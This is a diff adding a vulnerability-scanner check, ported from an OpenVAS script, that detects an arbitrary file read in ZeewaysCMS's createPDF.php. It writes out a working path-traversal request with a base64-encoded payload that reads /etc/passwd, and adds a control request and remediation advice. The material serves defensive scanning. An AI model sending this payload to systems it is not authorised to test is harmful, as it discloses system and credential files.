@@ -1,0 +1,91 @@
+# ZeewaysCMS — arbitrary file read through createPDF.php (targeturl parameter)
+#
+# createPDF.php of ZeewaysCMS reads the file named by the base64-encoded targeturl parameter and embeds it in a
+# generated PDF, so a path with ../ sequences discloses any file the web server can read.
+#
+# Detection (QoD 75, read-only): under the web root and /zeeways, GET //createPDF.php?targeturl=<base64 of
+# /../../../../../../../../etc/passwd>&&pay_id=4&&type=actual with the request line sent verbatim (the
+# double slash is part of the source request) must answer 200 with Content-Disposition: inline;
+# filename="download.pdf" and a PDF holding the BitsPerComponent and CreationDate keywords, as the source
+# checks. The same request for a random non-existent file under /etc/ must not return such a PDF (a server
+# that answers the same document for any path is not reported).
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_zeeways_multiple_vuln.nasl (GPL-2.0-only).
+# Improvement over the NASL: a control request for a random missing file rules out servers that always build
+# the same PDF.
+uid: 8530f9fe-dbb9-4a5b-9dd3-a62629b861c1
+name: "ZeewaysCMS createPDF.php arbitrary file read"
+description: |
+  The createPDF.php script of ZeewaysCMS embeds the file named by its base64-encoded targeturl parameter in a
+  generated PDF without restricting the path, which discloses files readable by the web server.
+
+  This check requests createPDF.php with a targeturl that points at /etc/passwd through ../ sequences and
+  reports the issue when the reply is HTTP 200 with the inline download.pdf disposition and a PDF holding the
+  image and creation-date keywords. A request for a random non-existent file must not return such a PDF.
+  Nothing is written to the target.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [zeeways, cms, file-read, path-traversal]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+# Source: OpenVAS/Greenbone NASL 2016/gb_zeeways_multiple_vuln.nasl (GPL-2.0-only)
+
+steps:
+  - id: gen
+    action: script
+    store_as: sc
+    code: |
+      #{ ctl: base64_encode("/../../../../../../../../etc/noctis" + rand_hex(6)) }
+
+  - id: init-pdf
+    action: set_var
+    var_name: pdf
+    var_value: {connected: false, banner: ""}
+    loop:
+      var: dir
+      over: ["", "/zeeways"]
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {connected: false, banner: ""}
+
+  - id: read
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET {{dir}}//createPDF.php?targeturl=Ly4uLy4uLy4uLy4uLy4uLy4uLy4uLy4uL2V0Yy9wYXNzd2Q=&&pay_id=4&&type=actual HTTP/1.1\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: pdf
+
+  - id: control
+    action: tcp_connect
+    condition: "pdf.connected && type_of(pdf.banner) == \"string\" && stridx(pdf.banner, \"BitsPerComponent\") >= 0"
+    port: "{{port}}"
+    send: "GET {{dir}}//createPDF.php?targeturl={{sc.ctl}}&&pay_id=4&&type=actual HTTP/1.1\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      let hit = |r| r.connected && type_of(r.banner) == "string" && ereg("^HTTP/1\\.[01] 200", r.banner) && stridx(r.banner, "Content-Disposition: inline; filename=\"download.pdf\"") >= 0 && stridx(r.banner, "BitsPerComponent") >= 0 && stridx(r.banner, "CreationDate") >= 0;
+      #{ ok: hit.call(pdf) && ctl.connected && !hit.call(ctl) }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "ZeewaysCMS createPDF.php arbitrary file read"
+        description: "A request to createPDF.php with a base64 targeturl that climbs to /etc/passwd returned a generated PDF, while a request for a random non-existent file did not: any file readable by the web server can be disclosed."
+        remediation: "Update ZeewaysCMS to a release that restricts the targeturl path, or remove createPDF.php and do not expose the application to untrusted users."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET {{dir}}//createPDF.php?targeturl=<base64 of /../../../../../../../../etc/passwd> returned download.pdf with the PDF keywords; a random non-existent file did not"
+      stop: true
